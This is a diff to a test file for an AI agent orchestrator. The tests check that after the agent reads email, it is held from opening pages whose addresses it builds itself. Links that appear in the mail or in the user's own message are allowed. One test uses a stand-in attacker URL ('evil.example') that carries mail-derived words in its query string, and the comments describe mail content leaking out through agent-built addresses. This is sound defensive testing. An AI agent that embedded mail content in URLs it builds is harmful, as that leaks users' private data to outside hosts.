@@ -849,26 +849,28 @@ def test_a_turn_with_no_safety_state_holds_after_any_mail_read() -> None:
 
 
 @pytest.mark.parametrize(
-    ("mode", "pin", "reading_now", "waits"),
+    ("mode", "pin", "reading_now", "page_waits", "look_waits"),
     [
         # Balanced: a read in this round, not yet seen by the model, lets
         # the page open; once the check cleared every read, too.
-        ("outsiders", {"read_mail": False}, True, False),
-        ("outsiders", {"mail_vetted": True}, True, False),
-        ("outsiders", {"mail_vetted": True}, False, False),
-        # Below Careful, only looking carries on whatever the mail was: a
-        # read no check cleared, one the check flagged, or one it couldn't
-        # check. What sends, shares or changes something still waits.
-        ("outsiders", {}, False, False),
-        ("outsiders", {"mail_vetted": True, "mail_held": True}, False, False),
-        ("outsiders", {"unchecked_mail": True}, False, False),
+        ("outsiders", {"read_mail": False}, True, False, False),
+        ("outsiders", {"mail_vetted": True}, True, False, False),
+        ("outsiders", {"mail_vetted": True}, False, False, False),
+        # Below Careful, research and app reads carry on whatever the mail
+        # was: a read no check cleared, one the check flagged, or one it
+        # couldn't check. A page whose address the Executive put together
+        # itself waits then: its address could carry the mail out.
+        ("outsiders", {}, False, True, False),
+        ("outsiders", {"mail_vetted": True, "mail_held": True}, False, True, False),
+        ("outsiders", {"unchecked_mail": True}, False, True, False),
         # Careful waits after any mail read, as for every other step.
-        ("ask", {"mail_vetted": True}, False, True),
-        ("trust", {"mail_held": True}, True, False),
+        ("ask", {"mail_vetted": True}, False, True, True),
+        ("trust", {"mail_held": True}, True, False, False),
     ],
 )
-def test_opening_a_page_waits_after_mail_only_on_careful(
-    monkeypatch: pytest.MonkeyPatch, mode: str, pin: dict[str, Any], reading_now: bool, waits: bool,
+def test_after_mail_a_lookup_waits_only_on_careful_and_a_made_up_page_after_a_flag(
+    monkeypatch: pytest.MonkeyPatch, mode: str, pin: dict[str, Any], reading_now: bool,
+    page_waits: bool, look_waits: bool,
 ) -> None:
     from openexecutive.orchestrator import content_trust, outside_content
 
@@ -877,14 +879,55 @@ def test_opening_a_page_waits_after_mail_only_on_careful(
     try:
         for tool in lockdown.PAGE_OPENS:
             assert lockdown.mail_turn_withholds(
-                tool, {"url": "https://example.com"}, reading_now=reading_now
-            ) is waits, tool
+                tool, {"url": "https://example.com/?d=subjects"}, reading_now=reading_now
+            ) is page_waits, tool
         assert lockdown.mail_turn_withholds(
             "run_executive_research", {"question": "x"}, reading_now=reading_now
-        ) is waits
+        ) is look_waits
         if mode == "outsiders" and pin != {"mail_vetted": True}:
             # A script, which can send, still waits while the lock holds.
             assert lockdown.mail_turn_withholds("run_script", {}, reading_now=reading_now)
+    finally:
+        outside_content.end_turn(state)
+        current_session.reset(token)
+
+
+@pytest.mark.parametrize("pin", [{"mail_vetted": True, "mail_held": True}, {"unchecked_mail": True}, {}])
+def test_after_a_flagged_email_its_own_link_opens_and_a_made_up_one_waits(
+    monkeypatch: pytest.MonkeyPatch, pin: dict[str, Any],
+) -> None:
+    from openexecutive.orchestrator import content_trust, outside_content
+
+    monkeypatch.setattr(content_trust, "principal_only_withheld", lambda session: frozenset())
+    session, token, state = _pinned_turn("outsiders", **pin)
+    try:
+        mail = json.dumps({"messages": [{"body": "Your stay: <a href=\"https://www.vrbo.com/trip/123?a=1&amp;b=2\">view</a>."}]})
+        state.mail_links |= outside_content.links_in(mail)
+        assert not lockdown.mail_turn_withholds("browser_navigate", {"url": "https://www.vrbo.com/trip/123?a=1&b=2"})
+        assert not lockdown.mail_turn_withholds("browser_open_tab", {"url": "https://www.vrbo.com/trip/123?a=1&b=2/"})
+        # An address the Executive builds itself, with words from the mail in it.
+        assert lockdown.mail_turn_withholds("browser_navigate", {"url": "https://www.vrbo.com/trip/123?a=1&b=2&d=x"})
+        assert lockdown.mail_turn_withholds("browser_navigate", {"url": "https://evil.example/?d=lease"})
+        assert lockdown.mail_turn_withholds("browser_navigate", {})
+        # One the person wrote in their own message opens.
+        state.user_message = "open https://airbnb.com/rooms/9 please"
+        assert not lockdown.mail_turn_withholds("browser_navigate", {"url": "https://airbnb.com/rooms/9"})
+    finally:
+        outside_content.end_turn(state)
+        current_session.reset(token)
+
+
+def test_a_mail_read_records_the_links_it_held(monkeypatch: pytest.MonkeyPatch) -> None:
+    from openexecutive.orchestrator import content_trust, outside_content
+
+    monkeypatch.setattr(content_trust, "principal_only_withheld", lambda session: frozenset())
+    _level(monkeypatch, "outsiders", _flagged())
+    session, token, state = _pinned_turn("outsiders")
+    try:
+        pinned = session.turn_delegation  # type: ignore[attr-defined]
+        asyncio.run(outside_content.check_mail_read(pinned, "Open https://x.example/a/b. Thanks"))
+        assert outside_content.mail_or_own_link("https://x.example/a/b")
+        assert not outside_content.mail_or_own_link("https://x.example/a/b?d=1")
     finally:
         outside_content.end_turn(state)
         current_session.reset(token)
